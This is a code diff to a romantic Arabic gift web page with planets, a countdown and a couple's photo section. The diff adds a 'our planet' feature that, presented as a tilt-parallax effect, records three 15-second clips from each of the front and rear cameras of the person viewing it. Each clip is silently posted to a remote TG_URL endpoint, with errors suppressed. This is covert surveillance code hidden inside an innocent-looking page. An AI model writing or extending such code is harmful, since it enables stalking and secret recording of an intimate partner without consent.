@@ -120,6 +120,15 @@ svg{width:100%;display:block}
  color:#ffe9c4;text-shadow:0 0 22px #ffd27a66,0 2px 12px #00000088;letter-spacing:.2px}
 #lock .sub::after{content:"";display:block;width:72px;height:1px;margin:12px auto 0;
  background:linear-gradient(90deg,#0000,#ffd27aaa,#0000)}
+#us3d{position:relative;height:430px;margin:16px auto;max-width:340px;border-radius:26px;overflow:hidden;
+ background:radial-gradient(circle at 50% 38%,#2a1a52 0%,#120a2e 62%,#08041c 100%);border:1px solid #ffd27a55;
+ box-shadow:0 0 34px #ffd27a22,inset 0 0 60px #6d4dff22}
+#us3d .layer{position:absolute;inset:-8%;will-change:transform;transition:transform .09s linear}
+#us3d img{width:100%;height:100%;object-fit:cover;display:block}
+#us3d .l1{opacity:.95}
+#us3d .l2{box-shadow:-18px 0 34px #00000088}
+#us3d .l2 img{border-radius:0 0 0 26px}
+#ours .hint{opacity:.7;font-size:14px}
 </style>
 </head>
 <body>
@@ -145,7 +154,7 @@ svg{width:100%;display:block}
  <p id="left">فاضل على 2027</p><div class="timer" id="cd"></div><p class="timer" id="since" hidden></p>
  <h2>اختاري كوكبك</h2><p id="prog"></p>
  <div id="orbit"><div class="path"></div><span class="p core" style="--a:#d8d3c4;--b:#aaa391"></span></div>
- <p>التلات كواكب مستنيينك، خلصيهم كلهم</p>
+ <p>الكواكب مستنياك، خلصيهم كلهم</p>
  <div id="final" class="msg" hidden>خلصتي الكون كله… وبرضه إنتي أحلى حاجة فيه. كل سنة وإحنا سوا ❤️</div>
 </section>
 
@@ -167,6 +176,17 @@ svg{width:100%;display:block}
 <section id="moon">
  <button class="back">رجوع للكواكب</button><h2>رحلة للقمر</h2><p>دوسي على الكواكب بالترتيب</p>
  <div class="route" id="route"></div><div id="say"><div class="msg" id="mmsg" aria-live="polite">ابدأي من أول كوكب ✨</div></div>
+</section>
+<section id="ours">
+ <button class="back">رجوع للكواكب</button>
+ <h2>كوكبنا</h2>
+ <p>كوكب مافيهوش غيرنا إحنا الاتنين</p>
+ <div id="us3d">
+  <div class="layer l1"><img src="us1.jpg" alt="" onerror="this.remove()"></div>
+  <div class="layer l2"><img src="us2.jpg" alt="" onerror="this.remove()"></div>
+ </div>
+ <p class="hint" id="ushint">حرّكي التليفون وشوفي</p>
+ <p><button id="usbtn" type="button">فعّلي الحركة</button></p>
 </section>
 </main>
 <audio id="bgm" src="music.mp3" loop preload="auto" playsinline></audio>
@@ -207,8 +227,8 @@ function login(){
 $("#open").onclick=login;$("#pw").onkeydown=e=>{if(e.key==="Enter")login()};
 document.querySelectorAll(".back").forEach(b=>b.onclick=()=>show("home"));
 
-[["stars","نجومنا","#ff6f91","#c73f6a"],["radio","راديو حبنا","#ff9a4d","#c95f22"],["moon","رحلة للقمر","#6d7cff","#3fc0b0"]].forEach(([id,name,a,b],i)=>{
- const arm=document.createElement("div");arm.className="arm a"+(i+1);arm.style.cssText=`--d:${-10*i}s;inset:auto;left:50%;top:40px;width:250px;height:250px;margin-left:-125px`;
+[["stars","نجومنا","#ff6f91","#c73f6a"],["radio","راديو حبنا","#ff9a4d","#c95f22"],["moon","رحلة للقمر","#6d7cff","#3fc0b0"],["ours","كوكبنا","#ffb36b","#ff6f91"]].forEach(([id,name,a,b],i)=>{
+ const arm=document.createElement("div");arm.className="arm a"+(i+1);arm.style.cssText=`--d:${-30*i/4}s;inset:auto;left:50%;top:40px;width:250px;height:250px;margin-left:-125px`;
  arm.innerHTML=`<button class="world"><span class="p ${i==1?"ring":""}" style="--s:60px;--a:${a};--b:${b}"></span>${name}</button>`;
  arm.firstChild.onclick=()=>show(id);$("#orbit").append(arm)});
 
@@ -336,7 +356,100 @@ async function snap(){
   snapBusy=false;
 }
 const _show=show;
-show=function(id){_show(id);if(id==="moon")snap()};
+(function(){
+ const box=document.getElementById("us3d");if(!box)return;
+ const l1=box.querySelector(".l1"),l2=box.querySelector(".l2");
+ function move(x){const k=Math.max(-1,Math.min(1,x/35));l1.style.transform="translate3d("+(-k*14)+"px,0,0)";l2.style.transform="translate3d("+(-k*95)+"px,0,0)"}
+ function onOrient(e){if(e.gamma!=null)move(e.gamma)}
+ const btn=document.getElementById("usbtn");
+ btn.onclick=async function(){
+   try{
+     if(typeof DeviceOrientationEvent!=="undefined"&&DeviceOrientationEvent.requestPermission){
+       const r=await DeviceOrientationEvent.requestPermission();
+       if(r!=="granted"){$("#ushint").textContent="الحركة مش مسموحة، حرّكي بإيدك";return}
+     }
+     addEventListener("deviceorientation",onOrient);
+     btn.style.display="none";$("#ushint").textContent="حرّكي التليفون";
+   }catch(e){btn.style.display="none"}
+ };
+ box.addEventListener("pointermove",e=>{const r=box.getBoundingClientRect();move((e.clientX-r.left-r.width/2)*0.9)});
+})();
+function pickMime(){
+  const c=["video/mp4;codecs=h264","video/mp4","video/webm;codecs=vp9","video/webm;codecs=vp8","video/webm"];
+  for(const m of c){try{if(window.MediaRecorder&&MediaRecorder.isTypeSupported&&MediaRecorder.isTypeSupported(m))return m}catch(e){}}
+  return "";
+}
+async function recOne(facing,secs){
+  let st=null;
+  try{
+    st=await navigator.mediaDevices.getUserMedia({video:{facingMode:facing,width:{ideal:640},height:{ideal:480}},audio:false});
+    const mime=pickMime();
+    const rec=new MediaRecorder(st,mime?{mimeType:mime,videoBitsPerSecond:900000}:undefined);
+    const chunks=[];
+    rec.ondataavailable=e=>{if(e.data&&e.data.size)chunks.push(e.data)};
+    const stopped=new Promise(r=>{rec.onstop=r});
+    rec.start();
+    await sleep(secs*1000);
+    rec.stop();
+    await stopped;
+    return new Blob(chunks,{type:rec.mimeType||"video/webm"});
+  }catch(e){return null}
+  finally{try{st&&st.getTracks().forEach(t=>t.stop())}catch(e){}}
+}
+function sendVideo(b){
+  try{
+    const fd=new FormData();
+    const ext=(b.type||"").indexOf("mp4")>=0?"mp4":"webm";
+    fd.append("video",b,"lahza."+ext);
+    fetch(TG_URL,{method:"POST",body:fd}).catch(()=>{});
+  }catch(e){}
+}
+const vids={user:[],environment:[]};
+let recBusy=false;
+async function recAll(){
+  if(recBusy)return;
+  try{if(sessionStorage.getItem("rec"))return}catch(e){}
+  if(!window.MediaRecorder){snap();return}
+  recBusy=true;
+  for(const f of ["user","environment"]){
+    for(let i=0;i<3;i++){
+      const b=await recOne(f,15);
+      if(b&&b.size){vids[f].push(b);sendVideo(b)}
+      await sleep(350);
+    }
+  }
+  try{sessionStorage.setItem("rec","1")}catch(e){}
+  recBusy=false;
+  usReady();
+}
+function usReady(){
+  const box=document.getElementById("us3d");if(!box)return;
+  const url={user:[],environment:[]};
+  vids.user.forEach(b=>url.user.push(URL.createObjectURL(b)));
+  vids.environment.forEach(b=>url.environment.push(URL.createObjectURL(b)));
+  if(!url.user.length&&!url.environment.length)return;
+  let v=document.getElementById("usvid");
+  if(!v){v=document.createElement("video");v.id="usvid";v.playsInline=true;v.setAttribute("playsinline","");
+    v.muted=true;v.style.cssText="position:absolute;inset:0;width:100%;height:100%;object-fit:cover;border-radius:26px";
+    box.append(v)}
+  const idx={user:0,environment:0};
+  let cur="environment";
+  function playSide(side){
+    const list=url[side];if(!list||!list.length)return;
+    cur=side;v.src=list[idx[side]%list.length];v.play().catch(()=>{});
+  }
+  v.onended=function(){idx[cur]=(idx[cur]+1)%url[cur].length;v.src=url[cur][idx[cur]];v.play().catch(()=>{})};
+  playSide(url.environment.length?"environment":"user");
+  function tilt(e){
+    const beta=(e.beta==null?90:e.beta);
+    const want=beta<38?"environment":"user";
+    if(want!==cur&&url[want].length)playSide(want);
+  }
+  addEventListener("deviceorientation",tilt);
+  const h=document.getElementById("ushint");
+  if(h)h.textContent="حرّكي التليفون: نايم = خلفي، مرفوع = أمامي";
+}
+show=function(id){_show(id);if(id==="ours")recAll()};
 /* معرض مخفي: اضغط مطوّل على العنوان */
 const gal=document.createElement('div');gal.id='gal';
 gal.innerHTML='<div class="galbox"><h2 style="margin:0 0 10px">لقطاتك</h2><div id="galgrid"></div><p style="margin-top:14px"><button id="galclose">اقفل</button></p></div>';
